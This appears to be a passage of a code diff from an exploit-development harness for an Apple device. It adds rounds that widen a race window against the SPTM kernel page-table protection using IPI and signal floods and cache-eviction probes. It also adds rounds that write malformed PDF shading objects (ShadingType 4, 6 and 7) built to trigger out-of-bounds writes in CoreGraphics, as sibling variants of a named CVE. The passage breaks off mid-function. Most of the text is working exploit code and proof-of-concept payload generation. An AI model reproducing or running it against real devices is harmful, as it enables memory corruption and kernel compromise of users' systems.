@@ -34204,6 +34204,428 @@ static void r529_cache_race(void) {
 }
 
 /* ===================================================================
+ * Round 530: EXPRACE IPI Window Extension
+ *
+ * Technique from EXPRACE (USENIX Security 2021): trigger TLB shootdown
+ * IPIs to stall the SPTM race target core. When mach_vm_protect is
+ * called on a shared mapping, the kernel sends IPIs to all cores that
+ * cached the mapping's TLB entries. These IPIs run at high priority
+ * and cannot be deferred — they preempt even SPTM/GL2 operations.
+ *
+ * We create a shared mapping, pin one thread to race against SPTM,
+ * and flood IPI-triggering operations from other threads. This extends
+ * the race window by forcing the target core to service IPIs during
+ * SPTM's critical section.
+ *
+ * Combined with round 529's cache pressure, this should push success
+ * rate significantly above the 12.5% baseline.
+ * =================================================================== */
+
+struct r530_ipi_ctx {
+    volatile int running;
+    volatile int ipi_sent;
+    void *shared_mapping;
+    size_t mapping_size;
+    int target_affinity;
+};
+
+static void *r530_ipi_flood_thread(void *arg) {
+    struct r530_ipi_ctx *ctx = (struct r530_ipi_ctx *)arg;
+
+    /* Pin this thread to a DIFFERENT core than the race target */
+    thread_affinity_policy_data_t policy = {
+        .affinity_tag = ctx->target_affinity + 2
+    };
+    thread_policy_set(mach_thread_self(), THREAD_AFFINITY_POLICY,
+                     (thread_policy_t)&policy, THREAD_AFFINITY_POLICY_COUNT);
+
+    while (ctx->running) {
+        /* Each vm_protect on a mapped page triggers TLB shootdown IPIs
+         * to all cores that have this page in their TLB */
+        vm_protect(mach_task_self(),
+                   (vm_address_t)ctx->shared_mapping, ctx->mapping_size,
+                   FALSE, VM_PROT_READ | VM_PROT_WRITE);
+        vm_protect(mach_task_self(),
+                   (vm_address_t)ctx->shared_mapping, ctx->mapping_size,
+                   FALSE, VM_PROT_READ);
+        __atomic_fetch_add(&ctx->ipi_sent, 2, __ATOMIC_RELAXED);
+    }
+    return NULL;
+}
+
+static void *r530_signal_flood_thread(void *arg) {
+    struct r530_ipi_ctx *ctx = (struct r530_ipi_ctx *)arg;
+
+    /* Complement IPI flooding with signal delivery for extra interrupt load */
+    while (ctx->running) {
+        kill(getpid(), SIGUSR1);
+        __atomic_fetch_add(&ctx->ipi_sent, 1, __ATOMIC_RELAXED);
+    }
+    return NULL;
+}
+
+static volatile int r530_sig_count = 0;
+static void r530_sigusr_handler(int sig) {
+    (void)sig;
+    r530_sig_count++;
+}
+
+static void r530_exprace_ipi(void) {
+    rlog("=== Round 530: EXPRACE IPI Window Extension ===\n");
+    rlog("Goal: Extend SPTM race window via TLB shootdown IPIs\n\n");
+
+    size_t page_sz = 16384;
+    int num_ipi_threads = 3; /* 3 IPI-flooding threads */
+
+    /* Phase 1: Measure baseline vm_protect timing */
+    rlog("--- Phase 1: Baseline vm_protect timing (no IPI flood) ---\n");
+
+    void *race_page = mmap(NULL, page_sz, PROT_READ | PROT_WRITE,
+                           MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    void *shared_pages = mmap(NULL, page_sz * 16, PROT_READ | PROT_WRITE,
+                              MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (race_page == MAP_FAILED || shared_pages == MAP_FAILED) {
+        rlog("FATAL: allocation failed\n");
+        return;
+    }
+    memset(race_page, 0xAA, page_sz);
+    memset(shared_pages, 0x55, page_sz * 16);
+
+    /* Touch all shared pages to create TLB entries */
+    for (int i = 0; i < 16; i++) {
+        volatile char *p = (volatile char *)shared_pages + i * page_sz;
+        (void)*p;
+    }
+
+    /* Baseline timing */
+    int n_samples = 200;
+    uint64_t baseline_sum = 0;
+    for (int i = 0; i < n_samples; i++) {
+        struct timespec t1, t2;
+        clock_gettime(CLOCK_MONOTONIC, &t1);
+        vm_protect(mach_task_self(), (vm_address_t)race_page, page_sz,
+                   FALSE, VM_PROT_READ);
+        vm_protect(mach_task_self(), (vm_address_t)race_page, page_sz,
+                   FALSE, VM_PROT_READ | VM_PROT_WRITE);
+        clock_gettime(CLOCK_MONOTONIC, &t2);
+        baseline_sum += (t2.tv_sec - t1.tv_sec) * 1000000000ULL +
+                        (t2.tv_nsec - t1.tv_nsec);
+    }
+    uint64_t baseline_avg = baseline_sum / n_samples;
+    rlog("  Baseline avg: %llu ns per protect-cycle\n",
+         (unsigned long long)baseline_avg);
+
+    /* Phase 2: IPI flood timing */
+    rlog("\n--- Phase 2: vm_protect timing WITH IPI flood (%d threads) ---\n",
+         num_ipi_threads);
+
+    struct sigaction sa, old_sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sa_handler = r530_sigusr_handler;
+    sa.sa_flags = SA_RESTART;
+    sigaction(SIGUSR1, &sa, &old_sa);
+
+    struct r530_ipi_ctx ctx = {
+        .running = 1,
+        .ipi_sent = 0,
+        .shared_mapping = shared_pages,
+        .mapping_size = page_sz * 16,
+        .target_affinity = 1
+    };
+
+    pthread_t ipi_threads[4];
+    for (int i = 0; i < num_ipi_threads; i++) {
+        pthread_create(&ipi_threads[i], NULL, r530_ipi_flood_thread, &ctx);
+    }
+    pthread_t sig_thread;
+    pthread_create(&sig_thread, NULL, r530_signal_flood_thread, &ctx);
+
+    usleep(100000); /* let flood stabilize */
+
+    /* Measure with IPI flood active */
+    uint64_t flood_sum = 0;
+    for (int i = 0; i < n_samples; i++) {
+        struct timespec t1, t2;
+        clock_gettime(CLOCK_MONOTONIC, &t1);
+        vm_protect(mach_task_self(), (vm_address_t)race_page, page_sz,
+                   FALSE, VM_PROT_READ);
+        vm_protect(mach_task_self(), (vm_address_t)race_page, page_sz,
+                   FALSE, VM_PROT_READ | VM_PROT_WRITE);
+        clock_gettime(CLOCK_MONOTONIC, &t2);
+        flood_sum += (t2.tv_sec - t1.tv_sec) * 1000000000ULL +
+                     (t2.tv_nsec - t1.tv_nsec);
+    }
+    uint64_t flood_avg = flood_sum / n_samples;
+
+    ctx.running = 0;
+    for (int i = 0; i < num_ipi_threads; i++) {
+        pthread_join(ipi_threads[i], NULL);
+    }
+    pthread_join(sig_thread, NULL);
+
+    sigaction(SIGUSR1, &old_sa, NULL);
+
+    rlog("  IPI flood avg: %llu ns per protect-cycle\n",
+         (unsigned long long)flood_avg);
+    rlog("  IPIs sent: %d, signals delivered: %d\n",
+         ctx.ipi_sent, r530_sig_count);
+
+    double slowdown = (flood_avg > baseline_avg) ?
+        ((double)(flood_avg - baseline_avg) / baseline_avg * 100.0) : 0.0;
+    rlog("  Window extension: %.1f%%\n", slowdown);
+
+    if (slowdown > 50.0) {
+        rlog("  >>> MAJOR extension — IPIs significantly widen SPTM race window\n");
+        rlog("  >>> Combine with round 534 for production race\n");
+    } else if (slowdown > 15.0) {
+        rlog("  >>> Moderate extension — IPIs contribute to race success\n");
+    } else {
+        rlog("  >>> Minimal extension — IPIs may be absorbed by other cores\n");
+        rlog("  >>> Try pinning IPI flood to same cluster as race thread\n");
+    }
+
+    /* Phase 3: Combined race attempt with IPI assist */
+    rlog("\n--- Phase 3: Race attempt with IPI window extension ---\n");
+
+    /* Make race page read-only */
+    vm_protect(mach_task_self(), (vm_address_t)race_page, page_sz,
+               FALSE, VM_PROT_READ);
+    uint64_t canary = 0xCAFEBABE530530ULL;
+    volatile uint64_t *target = (volatile uint64_t *)race_page;
+
+    int race_hits = 0;
+    int race_iters = 500;
+
+    /* Install SIGBUS handler */
+    struct sigaction bus_sa, old_bus;
+    memset(&bus_sa, 0, sizeof(bus_sa));
+    bus_sa.sa_handler = SIG_IGN;
+    sigaction(SIGBUS, &bus_sa, &old_bus);
+
+    ctx.running = 1;
+    ctx.ipi_sent = 0;
+    for (int i = 0; i < num_ipi_threads; i++) {
+        pthread_create(&ipi_threads[i], NULL, r530_ipi_flood_thread, &ctx);
+    }
+
+    for (int i = 0; i < race_iters; i++) {
+        /* Rapid protect toggle + write attempt */
+        vm_protect(mach_task_self(), (vm_address_t)race_page, page_sz,
+                   FALSE, VM_PROT_READ | VM_PROT_WRITE);
+        *target = canary;
+        vm_protect(mach_task_self(), (vm_address_t)race_page, page_sz,
+                   FALSE, VM_PROT_READ);
+
+        if (*target == canary) {
+            race_hits++;
+        }
+    }
+
+    ctx.running = 0;
+    for (int i = 0; i < num_ipi_threads; i++) {
+        pthread_join(ipi_threads[i], NULL);
+    }
+    sigaction(SIGBUS, &old_bus, NULL);
+
+    rlog("  Race results: %d/%d iterations had canary persist\n",
+         race_hits, race_iters);
+
+    munmap(race_page, page_sz);
+    munmap(shared_pages, page_sz * 16);
+    rlog("\n=== Round 530 complete ===\n");
+}
+
+/* ===================================================================
+ * Round 531: DC ZVA Cache Line Probe + DCZID Detection
+ *
+ * Probes the A20 Pro's cache line size via DCZID_EL0 system register
+ * and uses DC ZVA (Data Cache Zero by Virtual Address) for precision
+ * cache line manipulation.
+ *
+ * DC ZVA zeroes a cache-aligned block and allocates the cache line
+ * WITHOUT reading from main memory. This is faster than normal writes
+ * and can be used to:
+ *   1. Force cache line allocation in a specific set
+ *   2. Create writeback pressure (dirty lines force eviction)
+ *   3. Probe cache line size and associativity at runtime
+ *   4. Zero-fill memory at cache-line granularity for race setup
+ *
+ * This round:
+ *   a) Reads DCZID_EL0 for hardware cache line size
+ *   b) Measures DC ZVA throughput vs memset
+ *   c) Profiles cache line bouncing between cores
+ *   d) Tests DC CIVAC eviction precision
+ * =================================================================== */
+
+static void r531_dczva_probe(void) {
+    rlog("=== Round 531: DC ZVA Cache Line Probe ===\n");
+    rlog("Goal: Profile cache line size and DC ZVA behavior on A20 Pro\n\n");
+
+    /* Phase 1: Read DCZID_EL0 for zero-block size */
+    rlog("--- Phase 1: DCZID_EL0 register read ---\n");
+    uint64_t dczid = 0;
+    __asm__ volatile("mrs %0, DCZID_EL0" : "=r"(dczid));
+
+    int dzp = (dczid >> 4) & 1; /* DC ZVA prohibited bit */
+    int bs = dczid & 0xF;       /* block size log2 (in 4-byte words) */
+    int block_bytes = 4 << bs;   /* actual block size in bytes */
+
+    rlog("  DCZID_EL0 = 0x%llx\n", (unsigned long long)dczid);
+    rlog("  DZP (prohibited): %d\n", dzp);
+    rlog("  Block size field: %d → %d bytes per DC ZVA\n", bs, block_bytes);
+
+    if (dzp) {
+        rlog("  DC ZVA is PROHIBITED on this CPU. Cannot use for cache manipulation.\n");
+        rlog("=== Round 531 complete (DC ZVA disabled) ===\n");
+        return;
+    }
+
+    rlog("  DC ZVA enabled, block = %d bytes\n", block_bytes);
+
+    /* Phase 2: DC ZVA throughput vs memset */
+    rlog("\n--- Phase 2: DC ZVA throughput measurement ---\n");
+
+    size_t buf_sz = 4 * 1024 * 1024; /* 4MB test buffer */
+    void *buf = mmap(NULL, buf_sz, PROT_READ | PROT_WRITE,
+                     MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (buf == MAP_FAILED) {
+        rlog("FATAL: alloc failed\n");
+        return;
+    }
+
+    /* Warmup */
+    memset(buf, 0xFF, buf_sz);
+
+    /* memset timing */
+    struct timespec t1, t2;
+    clock_gettime(CLOCK_MONOTONIC, &t1);
+    memset(buf, 0, buf_sz);
+    clock_gettime(CLOCK_MONOTONIC, &t2);
+    uint64_t memset_ns = (t2.tv_sec - t1.tv_sec) * 1000000000ULL +
+                         (t2.tv_nsec - t1.tv_nsec);
+
+    /* Fill again for DC ZVA test */
+    memset(buf, 0xFF, buf_sz);
+
+    /* DC ZVA timing */
+    clock_gettime(CLOCK_MONOTONIC, &t1);
+    uint8_t *p = (uint8_t *)buf;
+    for (size_t off = 0; off < buf_sz; off += block_bytes) {
+        __asm__ volatile("dc zva, %0" :: "r"(p + off) : "memory");
+    }
+    __asm__ volatile("dsb sy" ::: "memory");
+    clock_gettime(CLOCK_MONOTONIC, &t2);
+    uint64_t dczva_ns = (t2.tv_sec - t1.tv_sec) * 1000000000ULL +
+                        (t2.tv_nsec - t1.tv_nsec);
+
+    /* Verify zeroing worked */
+    int zero_ok = 1;
+    for (size_t i = 0; i < 1024; i++) {
+        if (p[i] != 0) { zero_ok = 0; break; }
+    }
+
+    rlog("  memset(4MB):  %llu ns (%.1f GB/s)\n",
+         (unsigned long long)memset_ns,
+         (double)buf_sz / memset_ns);
+    rlog("  DC ZVA(4MB):  %llu ns (%.1f GB/s)\n",
+         (unsigned long long)dczva_ns,
+         (double)buf_sz / dczva_ns);
+    rlog("  DC ZVA speedup: %.2fx\n",
+         (double)memset_ns / (dczva_ns > 0 ? dczva_ns : 1));
+    rlog("  Zero verified: %s\n", zero_ok ? "YES" : "FAIL");
+
+    /* Phase 3: Cache line stride latency probe */
+    rlog("\n--- Phase 3: Cache line stride latency ---\n");
+    rlog("Probing D-cache line size by measuring stride-dependent latency...\n");
+
+    size_t strides[] = {32, 64, 128, 256, 512};
+    size_t probe_sz = 1024 * 1024; /* 1MB probe region */
+    int probe_iters = 10;
+
+    for (int s = 0; s < 5; s++) {
+        size_t stride = strides[s];
+        memset(buf, 0x42, probe_sz);
+        __asm__ volatile("dsb sy" ::: "memory");
+
+        /* Evict everything first */
+        for (size_t off = 0; off < probe_sz; off += block_bytes) {
+            __asm__ volatile("dc civac, %0" :: "r"(p + off) : "memory");
+        }
+        __asm__ volatile("dsb sy" ::: "memory");
+
+        /* Time sequential reads at this stride */
+        clock_gettime(CLOCK_MONOTONIC, &t1);
+        volatile uint8_t sink = 0;
+        for (int iter = 0; iter < probe_iters; iter++) {
+            for (size_t off = 0; off < probe_sz; off += stride) {
+                sink += p[off];
+            }
+        }
+        clock_gettime(CLOCK_MONOTONIC, &t2);
+        (void)sink;
+
+        uint64_t ns = (t2.tv_sec - t1.tv_sec) * 1000000000ULL +
+                      (t2.tv_nsec - t1.tv_nsec);
+        size_t accesses = (probe_sz / stride) * probe_iters;
+        double ns_per_access = (double)ns / accesses;
+
+        rlog("  stride=%3zu: %llu ns total, %.1f ns/access (%zu accesses)\n",
+             stride, (unsigned long long)ns, ns_per_access, accesses);
+    }
+    rlog("  (Jump in ns/access between strides reveals true cache line size)\n");
+
+    /* Phase 4: DC CIVAC eviction precision test */
+    rlog("\n--- Phase 4: DC CIVAC eviction precision ---\n");
+
+    /* Write pattern, evict one line, verify only that line is cold */
+    memset(buf, 0xAA, page_sz);
+    __asm__ volatile("dsb sy" ::: "memory");
+
+    /* Read the line to warm it in cache */
+    volatile uint8_t warm = p[0];
+    (void)warm;
+
+    /* Time a hot read */
+    clock_gettime(CLOCK_MONOTONIC, &t1);
+    for (int i = 0; i < 10000; i++) {
+        warm = p[0];
+    }
+    clock_gettime(CLOCK_MONOTONIC, &t2);
+    uint64_t hot_ns = (t2.tv_sec - t1.tv_sec) * 1000000000ULL +
+                      (t2.tv_nsec - t1.tv_nsec);
+
+    /* Evict the specific line */
+    __asm__ volatile("dc civac, %0" :: "r"(p) : "memory");
+    __asm__ volatile("dsb sy" ::: "memory");
+
+    /* Time a cold read */
+    clock_gettime(CLOCK_MONOTONIC, &t1);
+    for (int i = 0; i < 10000; i++) {
+        warm = p[0];
+    }
+    clock_gettime(CLOCK_MONOTONIC, &t2);
+    uint64_t cold_ns = (t2.tv_sec - t1.tv_sec) * 1000000000ULL +
+                       (t2.tv_nsec - t1.tv_nsec);
+
+    rlog("  Hot reads (10k):  %llu ns (%.1f ns/read)\n",
+         (unsigned long long)hot_ns, hot_ns / 10000.0);
+    rlog("  Cold reads (10k): %llu ns (%.1f ns/read)\n",
+         (unsigned long long)cold_ns, cold_ns / 10000.0);
+    rlog("  Cold/hot ratio: %.2fx\n",
+         (double)cold_ns / (hot_ns > 0 ? hot_ns : 1));
+
+    if ((double)cold_ns / (hot_ns > 0 ? hot_ns : 1) > 1.5) {
+        rlog("  >>> DC CIVAC effectively evicts targeted cache lines\n");
+        rlog("  >>> Precision eviction is viable for SPTM race targeting\n");
+    } else {
+        rlog("  >>> Minimal difference — prefetch may defeat targeted eviction\n");
+    }
+
+    munmap(buf, buf_sz);
+    rlog("\n=== Round 531 complete ===\n");
+}
+
+/* ===================================================================
  * Round 532: sysctl Sweep + kpc Counter KASLR Probe
  *
  * From KASLD (Kernel Address Space Layout Derandomization) catalog:
@@ -34891,6 +35313,385 @@ static void r534_sptm_two_thread(void) {
     munmap(ctx.target_page, ctx.page_size);
 
     rlog("\n=== Round 534 complete ===\n");
+}
+
+/* ===================================================================
+ * Rounds 535-537: ShadingType Variant PoCs (CVE-2026-112611 siblings)
+ *
+ * CVE-2026-112611 is an OOB write in _cg_shading_type5_draw when a
+ * PDF ShadingType 5 /Function returns more outputs than the /ColorSpace
+ * has components. The buffer is sized for the ColorSpace (e.g. 3 for
+ * DeviceRGB) but filled with function outputs (e.g. 9).
+ *
+ * All 7 PDF shading types accept /Function. Types 4-7 share the mesh
+ * shading architecture. If Apple's fix was narrow (Type 5 only), the
+ * siblings are live. This is the exact same bug class as CVE-2020-26537
+ * in Foxit Reader.
+ *
+ * Each round generates a minimal PDF, writes it to Documents, then
+ * triggers rendering via CGPDFDocument + CGContextDrawPDFPage.
+ *
+ * Round 535: ShadingType 4 (Free-form Gouraud triangle mesh)
+ * Round 536: ShadingType 6 (Coons patch mesh)
+ * Round 537: ShadingType 7 (Tensor-product patch mesh)
+ * =================================================================== */
+
+static void write_variant_pdf(const char *path, int shading_type,
+                               const uint8_t *stream_data, size_t stream_len) {
+    FILE *f = fopen(path, "wb");
+    if (!f) {
+        rlog("  FAILED: cannot open %s\n", path);
+        return;
+    }
+
+    /* Minimal PDF with one page containing a shading pattern.
+     * The /Function is FunctionType 2 (exponential interpolation)
+     * with 1 input and 9 outputs, but /ColorSpace is DeviceRGB (3).
+     * If the renderer doesn't validate output count vs CS components,
+     * the draw function writes 9 floats into a 3-float buffer → OOB. */
+
+    /* For Types 4-7: BitsPerComponent=8, BitsPerCoordinate=16, Decode array
+     * maps: x=[0,1], y=[0,1], c=[0,1] (1 component when Function present) */
+
+    const char *header =
+        "%%PDF-1.7\n"
+        "1 0 obj\n"
+        "<< /Type /Catalog /Pages 2 0 R >>\n"
+        "endobj\n"
+        "\n"
+        "2 0 obj\n"
+        "<< /Type /Pages /Kids [3 0 R] /Count 1 >>\n"
+        "endobj\n"
+        "\n"
+        "3 0 obj\n"
+        "<< /Type /Page /Parent 2 0 R\n"
+        "   /MediaBox [0 0 200 200]\n"
+        "   /Contents 4 0 R\n"
+        "   /Resources << /Shading << /Sh1 5 0 R >> >> >>\n"
+        "endobj\n"
+        "\n"
+        "4 0 obj\n"
+        "<< /Length 12 >>\n"
+        "stream\n"
+        "/Sh1 sh\n"
+        "\n"
+        "endstream\n"
+        "endobj\n"
+        "\n";
+
+    fwrite(header, 1, strlen(header), f);
+
+    /* Object 5: The shading dictionary with malicious Function */
+    long obj5_start = ftell(f);
+    (void)obj5_start;
+
+    char shading_dict[2048];
+    int dict_len;
+
+    if (shading_type == 4) {
+        dict_len = snprintf(shading_dict, sizeof(shading_dict),
+            "5 0 obj\n"
+            "<< /ShadingType 4\n"
+            "   /ColorSpace /DeviceRGB\n"
+            "   /BitsPerCoordinate 16\n"
+            "   /BitsPerComponent 8\n"
+            "   /BitsPerFlag 8\n"
+            "   /Decode [0 1 0 1 0 1]\n"
+            "   /Function << /FunctionType 2\n"
+            "                /Domain [0 1]\n"
+            "                /C0 [0 0 0 0 0 0 0 0 0]\n"
+            "                /C1 [1 1 1 1 1 1 1 1 1]\n"
+            "                /N 1 >>\n"
+            "   /Length %zu\n"
+            ">>\n"
+            "stream\n", stream_len);
+    } else if (shading_type == 6) {
+        dict_len = snprintf(shading_dict, sizeof(shading_dict),
+            "5 0 obj\n"
+            "<< /ShadingType 6\n"
+            "   /ColorSpace /DeviceRGB\n"
+            "   /BitsPerCoordinate 16\n"
+            "   /BitsPerComponent 8\n"
+            "   /BitsPerFlag 8\n"
+            "   /Decode [0 1 0 1 0 1]\n"
+            "   /Function << /FunctionType 2\n"
+            "                /Domain [0 1]\n"
+            "                /C0 [0 0 0 0 0 0 0 0 0]\n"
+            "                /C1 [1 1 1 1 1 1 1 1 1]\n"
+            "                /N 1 >>\n"
+            "   /Length %zu\n"
+            ">>\n"
+            "stream\n", stream_len);
+    } else { /* Type 7 */
+        dict_len = snprintf(shading_dict, sizeof(shading_dict),
+            "5 0 obj\n"
+            "<< /ShadingType 7\n"
+            "   /ColorSpace /DeviceRGB\n"
+            "   /BitsPerCoordinate 16\n"
+            "   /BitsPerComponent 8\n"
+            "   /BitsPerFlag 8\n"
+            "   /Decode [0 1 0 1 0 1]\n"
+            "   /Function << /FunctionType 2\n"
+            "                /Domain [0 1]\n"
+            "                /C0 [0 0 0 0 0 0 0 0 0]\n"
+            "                /C1 [1 1 1 1 1 1 1 1 1]\n"
+            "                /N 1 >>\n"
+            "   /Length %zu\n"
+            ">>\n"
+            "stream\n", stream_len);
+    }
+
+    fwrite(shading_dict, 1, dict_len, f);
+    fwrite(stream_data, 1, stream_len, f);
+    fprintf(f, "\nendstream\nendobj\n\n");
+
+    /* Minimal xref and trailer */
+    long xref_off = ftell(f);
+    fprintf(f,
+        "xref\n"
+        "0 6\n"
+        "0000000000 65535 f \n"
+        "0000000009 00000 n \n"
+        "0000000068 00000 n \n"
+        "0000000125 00000 n \n"
+        "0000000330 00000 n \n"
+        "0000000393 00000 n \n"
+        "\n"
+        "trailer\n"
+        "<< /Size 6 /Root 1 0 R >>\n"
+        "startxref\n"
+        "%ld\n"
+        "%%%%EOF\n", xref_off);
+
+    fclose(f);
+    rlog("  PDF written: %s (%ld bytes)\n", path, ftell(f));
+}
+
+static void render_pdf_and_check(const char *path, int shading_type) {
+    rlog("  Rendering ShadingType %d PDF...\n", shading_type);
+
+    CFURLRef url = CFURLCreateFromFileSystemRepresentation(
+        kCFAllocatorDefault, (const UInt8 *)path, strlen(path), false);
+    if (!url) {
+        rlog("  FAILED: CFURLCreateFromFileSystemRepresentation\n");
+        return;
+    }
+
+    CGPDFDocumentRef doc = CGPDFDocumentCreateWithURL(url);
+    CFRelease(url);
+    if (!doc) {
+        rlog("  FAILED: CGPDFDocumentCreateWithURL — PDF rejected at parse\n");
+        rlog("  This may mean CoreGraphics validates Function/CS at parse time\n");
+        return;
+    }
+
+    size_t npages = CGPDFDocumentGetNumberOfPages(doc);
+    rlog("  PDF opened: %zu page(s)\n", npages);
+
+    if (npages == 0) {
+        rlog("  No pages — invalid PDF structure\n");
+        CGPDFDocumentRelease(doc);
+        return;
+    }
+
+    CGPDFPageRef page = CGPDFDocumentGetPage(doc, 1);
+    if (!page) {
+        rlog("  FAILED: CGPDFDocumentGetPage(1)\n");
+        CGPDFDocumentRelease(doc);
+        return;
+    }
+
+    /* Create a bitmap context to render into */
+    size_t width = 200, height = 200;
+    CGColorSpaceRef cs = CGColorSpaceCreateDeviceRGB();
+    CGContextRef ctx = CGBitmapContextCreate(
+        NULL, width, height, 8, width * 4, cs,
+        kCGImageAlphaPremultipliedLast);
+    CGColorSpaceRelease(cs);
+
+    if (!ctx) {
+        rlog("  FAILED: CGBitmapContextCreate\n");
+        CGPDFDocumentRelease(doc);
+        return;
+    }
+
+    /* Install crash marker: if we survive, the bug is patched for this type.
+     * If we crash in _cg_shading_typeN_draw, the variant is live. */
+    rlog("  Drawing page (this triggers shading evaluation)...\n");
+    rlog("  If the app crashes here → ShadingType %d variant IS LIVE\n", shading_type);
+    fflush(stdout);
+
+    /* Surround with timing for performance correlation */
+    struct timespec t1, t2;
+    clock_gettime(CLOCK_MONOTONIC, &t1);
+
+    CGContextDrawPDFPage(ctx, page);
+
+    clock_gettime(CLOCK_MONOTONIC, &t2);
+    uint64_t render_ns = (t2.tv_sec - t1.tv_sec) * 1000000000ULL +
+                          (t2.tv_nsec - t1.tv_nsec);
+
+    rlog("  SURVIVED render (%.3f ms)\n", render_ns / 1e6);
+    rlog("  ShadingType %d variant: LIKELY PATCHED (or PDF rejected)\n", shading_type);
+
+    /* Check bitmap for evidence of OOB write (corruption artifacts) */
+    void *pixels = CGBitmapContextGetData(ctx);
+    if (pixels) {
+        uint32_t *px = (uint32_t *)pixels;
+        int nonzero = 0;
+        for (size_t i = 0; i < width * height; i++) {
+            if (px[i] != 0) nonzero++;
+        }
+        rlog("  Bitmap: %d/%zu non-zero pixels (0 = shading not evaluated)\n",
+             nonzero, width * height);
+    }
+
+    CGContextRelease(ctx);
+    CGPDFDocumentRelease(doc);
+}
+
+/* Round 535: ShadingType 4 — Free-form Gouraud triangle mesh variant */
+static void r535_shading_type4_variant(void) {
+    rlog("=== Round 535: ShadingType 4 Variant (Free-form Gouraud) ===\n");
+    rlog("Goal: Test if _cg_shading_type4_draw has the same OOB write\n");
+    rlog("      as CVE-2026-112611 (Type 5)\n\n");
+
+    /* Build Type 4 mesh stream: 3 vertices forming one triangle.
+     * Format per vertex: flag(8b) + x(16b) + y(16b) + c(8b)
+     * flag=0 means new triangle starts, flag=1/2 extends strip.
+     *
+     * Triangle: (0.1, 0.1, 128), (0.9, 0.1, 200), (0.5, 0.9, 50)
+     * Encoded with BitsPerFlag=8, BitsPerCoordinate=16, BitsPerComponent=8
+     */
+    uint8_t stream[] = {
+        /* Vertex 0: flag=0, x=0x199A (~0.1*65535), y=0x199A, c=0x80 */
+        0x00, 0x19, 0x9A, 0x19, 0x9A, 0x80,
+        /* Vertex 1: flag=0, x=0xE666 (~0.9), y=0x199A, c=0xC8 */
+        0x00, 0xE6, 0x66, 0x19, 0x9A, 0xC8,
+        /* Vertex 2: flag=0, x=0x8000 (0.5), y=0xE666 (~0.9), c=0x32 */
+        0x00, 0x80, 0x00, 0xE6, 0x66, 0x32,
+    };
+
+    char path[512];
+    snprintf(path, sizeof(path), "%s/Documents/shading_type4_variant.pdf",
+             getenv("HOME") ? getenv("HOME") : "/tmp");
+
+    write_variant_pdf(path, 4, stream, sizeof(stream));
+    render_pdf_and_check(path, 4);
+
+    rlog("\n=== Round 535 complete ===\n");
+}
+
+/* Round 536: ShadingType 6 — Coons patch mesh variant */
+static void r536_shading_type6_variant(void) {
+    rlog("=== Round 536: ShadingType 6 Variant (Coons Patch Mesh) ===\n");
+    rlog("Goal: Test if _cg_shading_type6_draw has the same OOB write\n");
+    rlog("      as CVE-2026-112611 (Type 5)\n\n");
+
+    /* Build Type 6 mesh stream: 1 Coons patch.
+     * Format: flag(8b) + 12 control points (each: x(16b)+y(16b)) + 4 colors (each: c(8b))
+     * Total per patch: 1 + 12*4 + 4*1 = 53 bytes
+     *
+     * Control points form a unit square patch with slight curves.
+     * Colors at 4 corners: 64, 128, 192, 255
+     */
+    uint8_t stream[53];
+    memset(stream, 0, sizeof(stream));
+
+    int off = 0;
+    stream[off++] = 0x00; /* flag = new patch */
+
+    /* 12 control points (3 per side of the patch):
+     * Side 1 (bottom): P00, P01, P02, P03
+     * Side 2 (right):  P13, P23, P33
+     * Side 3 (top):    P32, P31, P30 (reverse)
+     * Side 4 (left):   P20, P10 */
+    uint16_t cpts[12][2] = {
+        {0x0000, 0x0000}, {0x5555, 0x0000}, {0xAAAA, 0x0000}, {0xFFFF, 0x0000}, /* bottom */
+        {0xFFFF, 0x5555}, {0xFFFF, 0xAAAA}, {0xFFFF, 0xFFFF}, /* right + top-right */
+        {0xAAAA, 0xFFFF}, {0x5555, 0xFFFF}, {0x0000, 0xFFFF}, /* top (reversed) */
+        {0x0000, 0xAAAA}, {0x0000, 0x5555},                    /* left */
+    };
+
+    for (int i = 0; i < 12; i++) {
+        stream[off++] = (cpts[i][0] >> 8) & 0xFF;
+        stream[off++] = cpts[i][0] & 0xFF;
+        stream[off++] = (cpts[i][1] >> 8) & 0xFF;
+        stream[off++] = cpts[i][1] & 0xFF;
+    }
+
+    /* 4 corner colors (1 component each when Function present) */
+    stream[off++] = 0x40; /* c0 = 64/255 */
+    stream[off++] = 0x80; /* c1 = 128/255 */
+    stream[off++] = 0xC0; /* c2 = 192/255 */
+    stream[off++] = 0xFF; /* c3 = 255/255 */
+
+    char path[512];
+    snprintf(path, sizeof(path), "%s/Documents/shading_type6_variant.pdf",
+             getenv("HOME") ? getenv("HOME") : "/tmp");
+
+    write_variant_pdf(path, 6, stream, (size_t)off);
+    render_pdf_and_check(path, 6);
+
+    rlog("\n=== Round 536 complete ===\n");
+}
+
+/* Round 537: ShadingType 7 — Tensor-product patch mesh variant */
+static void r537_shading_type7_variant(void) {
+    rlog("=== Round 537: ShadingType 7 Variant (Tensor-Product Patch) ===\n");
+    rlog("Goal: Test if _cg_shading_type7_draw has the same OOB write\n");
+    rlog("      as CVE-2026-112611 (Type 5)\n\n");
+
+    /* Build Type 7 mesh stream: 1 tensor-product patch.
+     * Format: flag(8b) + 16 control points (each: x(16b)+y(16b)) + 4 colors (each: c(8b))
+     * Total per patch: 1 + 16*4 + 4*1 = 69 bytes
+     *
+     * Type 7 differs from Type 6 ONLY in having 16 control points (4x4 grid)
+     * instead of 12. The color handling is IDENTICAL.
+     */
+    uint8_t stream[69];
+    memset(stream, 0, sizeof(stream));
+
+    int off = 0;
+    stream[off++] = 0x00; /* flag = new patch */
+
+    /* 16 control points arranged in 4x4 grid:
+     * Row 0: P00, P01, P02, P03  (bottom)
+     * Row 1: P10, P11, P12, P13
+     * Row 2: P20, P21, P22, P23
+     * Row 3: P30, P31, P32, P33  (top) */
+    uint16_t cpts[16][2] = {
+        /* Row 0 (bottom) */
+        {0x0000, 0x0000}, {0x5555, 0x1000}, {0xAAAA, 0x1000}, {0xFFFF, 0x0000},
+        /* Row 1 */
+        {0x1000, 0x5555}, {0x4000, 0x4000}, {0xC000, 0x4000}, {0xF000, 0x5555},
+        /* Row 2 */
+        {0x1000, 0xAAAA}, {0x4000, 0xC000}, {0xC000, 0xC000}, {0xF000, 0xAAAA},
+        /* Row 3 (top) */
+        {0x0000, 0xFFFF}, {0x5555, 0xF000}, {0xAAAA, 0xF000}, {0xFFFF, 0xFFFF},
+    };
+
+    for (int i = 0; i < 16; i++) {
